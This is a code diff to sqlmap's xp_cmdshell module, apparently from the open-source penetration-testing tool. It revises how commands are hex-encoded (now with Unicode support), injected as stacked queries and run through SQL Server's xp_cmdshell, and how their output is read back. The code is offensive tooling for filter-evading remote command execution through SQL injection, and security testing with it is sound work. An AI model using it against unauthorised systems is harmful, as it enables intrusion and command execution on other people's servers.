@@ -5,6 +5,8 @@ Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
+import re
+
 from lib.core.agent import agent
 from lib.core.common import Backend
 from lib.core.common import flattenValue
@@ -22,6 +24,7 @@ from lib.core.common import readInput
 from lib.core.common import wasLastResponseDelayed
 from lib.core.compat import xrange
 from lib.core.convert import encodeHex
+from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
@@ -34,6 +37,7 @@ from lib.core.enums import PAYLOAD
 from lib.core.exception import SqlmapUnsupportedFeatureException
 from lib.core.threads import getCurrentThreadData
 from lib.request import inject
+from thirdparty import six
 
 class XP_cmdshell(object):
     """
@@ -109,14 +113,6 @@ class XP_cmdshell(object):
 
         if output == "1":
             logger.info("xp_cmdshell extended procedure is usable")
-        elif isNoneValue(output) and conf.dbmsCred:
-            errMsg = "it seems that the temporary directory ('%s') used for " % self.getRemoteTempPath()
-            errMsg += "storing console output within the back-end file system "
-            errMsg += "does not have write permissions for the DBMS process. "
-            errMsg += "You are advised to manually adjust it with option "
-            errMsg += "'--tmp-path' or you won't be able to retrieve "
-            errMsg += "the command(s) output"
-            logger.error(errMsg)
         elif isNoneValue(output):
             logger.error("unable to retrieve xp_cmdshell output")
         else:
@@ -136,7 +132,7 @@ class XP_cmdshell(object):
             lines = fileContent.split("\n")
 
         for line in lines:
-            echoedLine = "echo %s " % line
+            echoedLine = "echo %s " % line if line.strip() else "echo. "  # Note: 'echo' alone writes 'ECHO is on.'
             echoedLine += ">> \"%s\\%s\"" % (tmpPath, randDestFile)
             echoedLines.append(echoedLine)
 
@@ -154,19 +150,15 @@ class XP_cmdshell(object):
             self.xpCmdshellExecCmd(cmd.rstrip(" & "))
 
     def xpCmdshellForgeCmd(self, cmd, insertIntoTable=None):
-        # When user provides DBMS credentials (with --dbms-cred) we need to
-        # redirect the command standard output to a temporary file in order
-        # to retrieve it afterwards
-        # NOTE: this does not need to be done when the command is 'del' to
-        # delete the temporary file
-        if conf.dbmsCred and insertIntoTable:
-            self.tmpFile = "%s/tmpc%s.txt" % (conf.tmpPath, randomStr(lowercase=True))
-            cmd = "%s > \"%s\"" % (cmd, self.tmpFile)
-
         # Obfuscate the command to execute, also useful to bypass filters
         # on single-quotes
         self._randStr = randomStr(lowercase=True)
-        self._forgedCmd = "DECLARE @%s VARCHAR(8000);" % self._randStr
+        dataType = "VARCHAR(8000)"
+
+        if re.search(r"[^\x00-\x7f]", getUnicode(cmd)):
+            dataType, cmd = "NVARCHAR(4000)", getUnicode(cmd).encode("utf-16-le")
+
+        self._forgedCmd = "DECLARE @%s %s;" % (self._randStr, dataType)
 
         try:
             self._forgedCmd += "SET @%s=%s;" % (self._randStr, "0x%s" % encodeHex(cmd, binary=False))
@@ -174,11 +166,8 @@ class XP_cmdshell(object):
             self._forgedCmd += "SET @%s='%s';" % (self._randStr, cmd)
 
         # Insert the command standard output into a support table,
-        # 'sqlmapoutput', except when DBMS credentials are provided because
-        # it does not work unfortunately, BULK INSERT needs to be used to
-        # retrieve the output when OPENROWSET is used hence the redirection
-        # to a temporary file from above
-        if insertIntoTable and not conf.dbmsCred:
+        # 'sqlmapoutput'
+        if insertIntoTable:
             self._forgedCmd += "INSERT INTO %s(data) " % insertIntoTable
 
         self._forgedCmd += "EXEC %s @%s" % (self.xpCmdshellStr, self._randStr)
@@ -191,7 +180,7 @@ class XP_cmdshell(object):
     def xpCmdshellEvalCmd(self, cmd, first=None, last=None):
         output = None
 
-        if conf.direct:
+        if conf.direct and not conf.dbmsCred:
             output = self.xpCmdshellExecCmd(cmd)
 
             if output and isinstance(output, (list, tuple)):
@@ -205,15 +194,10 @@ class XP_cmdshell(object):
 
                 output = new_output
         else:
-            inject.goStacked(self.xpCmdshellForgeCmd(cmd, self.cmdTblName))
+            inject.goStacked(self.xpCmdshellForgeCmd(cmd, self.getFullTblName(self.cmdTblName)))
 
-            # When user provides DBMS credentials (with --dbms-cred), the
-            # command standard output is redirected to a temporary file
-            # The file needs to be copied to the support table,
-            # 'sqlmapoutput'
-            if conf.dbmsCred:
-                inject.goStacked("BULK INSERT %s FROM '%s' WITH (CODEPAGE='RAW', FIELDTERMINATOR='%s', ROWTERMINATOR='%s')" % (self.cmdTblName, self.tmpFile, randomStr(10), randomStr(10)))
-                self.delRemoteFile(self.tmpFile)
+            # Note: xp_cmdshell returns blank lines as NULLs (otherwise shown as a word 'NULL')
+            inject.goStacked("UPDATE %s SET %s=CHAR(32) WHERE %s IS NULL" % (self.cmdTblName, self.tblField, self.tblField))
 
             query = "SELECT %s FROM %s ORDER BY id" % (self.tblField, self.cmdTblName)
 
@@ -242,6 +226,9 @@ class XP_cmdshell(object):
                     _ += "%s\n" % line
 
                 output = _.rstrip('\n')
+
+        if isinstance(output, six.string_types) and not output.strip():
+            output = None
 
         return output
 
@@ -285,7 +272,8 @@ class XP_cmdshell(object):
                             warnMsg += "because sp_OACreate is disabled"
                             logger.warning(warnMsg)
 
-            hashDBWrite(HASHDB_KEYS.KB_XP_CMDSHELL_AVAILABLE, kb.xpCmdshellAvailable)
+            if self.xpCmdshellStr == "master..xp_cmdshell":  # Note: created procedure is being removed during the cleanup
+                hashDBWrite(HASHDB_KEYS.KB_XP_CMDSHELL_AVAILABLE, kb.xpCmdshellAvailable)
 
             if not kb.xpCmdshellAvailable:
                 errMsg = "unable to proceed without xp_cmdshell"
